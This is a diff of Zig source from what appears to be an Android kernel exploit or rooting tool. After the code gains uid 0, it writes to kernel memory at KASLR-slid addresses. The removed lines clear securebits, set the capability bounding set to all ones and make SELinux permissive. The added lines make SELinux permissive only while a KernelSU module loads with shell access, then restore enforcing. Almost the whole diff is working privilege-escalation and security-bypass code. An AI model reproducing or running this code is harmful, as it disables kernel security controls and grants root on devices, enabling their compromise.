@@ -697,62 +697,36 @@ pub fn main() void {
     }
     log.print("[ROOTPROOF] uid=0 euid=0 gid=0 egid=0 CapEff={x}\n", .{st.cap_eff});
 
-    // ---- 11.5 SELinux enforcing -> 0 (global selinux_state.enforcing) ----
-    if (readEnforce()) |enf_before| {
-        log.print("[*] selinux enforce before={d}\n", .{enf_before});
-        if (enf_before != 0) {
-            const selinux_runtime = target.LINK_SELINUX_STATE +% g_slide;
-            writeVerified(selinux_runtime, 1) catch |e| {
-                log.print("[!] selinux write failed: {s}\n", .{@errorName(e)});
-            };
-            const enf_after = readEnforce() catch 99;
-            if (enf_after == 0) {
-                log.print("[+] SELINUX_PERMISSIVE enforce=0 addr={x}\n", .{selinux_runtime});
-            } else {
-                log.print("[!] selinux enforce after write={d} (expected 0)\n", .{enf_after});
-            }
-        } else {
-            log.print("[i] selinux already permissive\n", .{});
-        }
-    } else |e| log.print("[!] read selinux enforce failed: {s}\n", .{@errorName(e)});
-
-    // ---- 11.6 securebits -> 0 (allow uid 0 exec to gain root caps) ----
-    if (g_securebits != 0) {
-        if (g_securebits > 0x7ffff) {
-            log.print("[!] securebits={d} too large for single decrement\n", .{g_securebits});
-        } else {
-            writeVerified(cred + target.CRED_SECUREBITS, @intCast(g_securebits)) catch |e| {
-                log.print("[!] securebits write failed: {s}\n", .{@errorName(e)});
-            };
-            const sb2 = sys.prctl(27, 0, 0, 0, 0) catch 0xffffffff;
-            log.print("[+] SECUREBITS clear: {d}->{d} pool_left={d}\n", .{ g_securebits, sb2, g_pool_n });
-        }
-    }
-
-    // ---- 11.7 cap_bset (bounding set) -> all ones so exec keeps full caps ----
-    {
-        const stb = status.read() catch |e| {
-            log.print("[!] read status (bset) failed: {s}\n", .{@errorName(e)});
-            hold("read status failed (bset)");
-        };
-        if (stb.cap_bnd != 0xffffffffffffffff) {
-            subtractToAllOnes(cred + target.CRED_CAP_BSET, @truncate(stb.cap_bnd)) catch |e| {
-                log.print("[!] bset low write failed: {s}\n", .{@errorName(e)});
-            };
-            subtractToAllOnes(cred + target.CRED_CAP_BSET + 4, @truncate(stb.cap_bnd >> 32)) catch |e| {
-                log.print("[!] bset high write failed: {s}\n", .{@errorName(e)});
-            };
-            const stb2 = status.read() catch |e| {
-                log.print("[!] read status (bset result) failed: {s}\n", .{@errorName(e)});
-                hold("read status failed (bset result)");
-            };
-            log.print("[+] CAP_BSET: {x} -> {x} pool_left={d}\n", .{ stb.cap_bnd, stb2.cap_bnd, g_pool_n });
-        }
-    }
-
-    // ---- 11.8 load KernelSU LKM (generic symbol rebinding) ----
+    // ---- 11.5 load KernelSU LKM (generic symbol rebinding) ----------------
+    // SELinux is made permissive only around finit_module (it is only needed
+    // for the kernel_load_module check), as late as possible and skipped when
+    // KernelSU is already live.  It is restored to enforcing=1 right after
+    // the load attempt so the device is never left globally permissive.
     {
         var ksu_live = ksu.moduleLive();
+        var enforce_changed = false;
+        if (!ksu_live) {
+            if (readEnforce()) |enf_before| {
+                if (enf_before != 0) {
+                    const selinux_runtime = target.LINK_SELINUX_STATE +% g_slide;
+                    writeVerified(selinux_runtime, 1) catch |e| {
+                        log.print("[!] selinux write failed: {s}\n", .{@errorName(e)});
+                    };
+                    const enf_after = readEnforce() catch 99;
+                    if (enf_after == 0) {
+                        enforce_changed = true;
+                        log.print("[*] selinux permissive for LKM load (addr={x})\n", .{selinux_runtime});
+                    } else {
+                        log.print("[!] selinux enforce after write={d} (expected 0)\n", .{enf_after});
+                    }
+                } else {
+                    log.print("[i] selinux already permissive\n", .{});
+                }
+            } else |e| log.print("[!] read selinux enforce failed: {s}\n", .{@errorName(e)});
+        } else {
+            log.print("[i] kernelsu already live; skipping SELinux permissive\n", .{});
+        }
+
         if (ksu.loadFile(KSU_KO, g_slide, "allow_shell=1")) |kst| {
             log.print("[+] KSU_INPROC_FINIT ok bound={d} missing={d} size={d}\n", .{ kst.bound, kst.missing, kst.size });
             ksu_live = true;
@@ -763,6 +737,24 @@ pub fn main() void {
         // Do NOT auto-load auxiliary helper modules: they are not needed for
         // `su`, and helpers that register hot-path kprobes (e.g. invoke_syscall)
         // cause system-wide CPU / battery drain.
+
+        // KernelSU's late-load init sets enforcing=1 on success; verify and
+        // also restore via selinuxfs so an EEXIST/failed load can never leave
+        // the device globally permissive.
+        if (enforce_changed) {
+            if ((readEnforce() catch 1) == 0) {
+                util.writeFile("/sys/fs/selinux/enforce", "1") catch |e| {
+                    log.print("[!] selinux enforce restore failed: {s}\n", .{@errorName(e)});
+                };
+            }
+            const enf_final = readEnforce() catch 99;
+            if (enf_final == 1) {
+                log.print("[+] SELINUX_RESTORED enforce=1\n", .{});
+            } else {
+                log.print("[!] SELINUX_RESTORE_FAILED enforce={d}\n", .{enf_final});
+            }
+        }
+
         ksu_live = ksu.moduleLive();
         const stf = status.read() catch st;
         log.print("[+] ROOT_PROOF uid={d} euid={d} capeff={x} capbnd={x} kernelsu_live={} enforce={d} pool_left={d}\n", .{
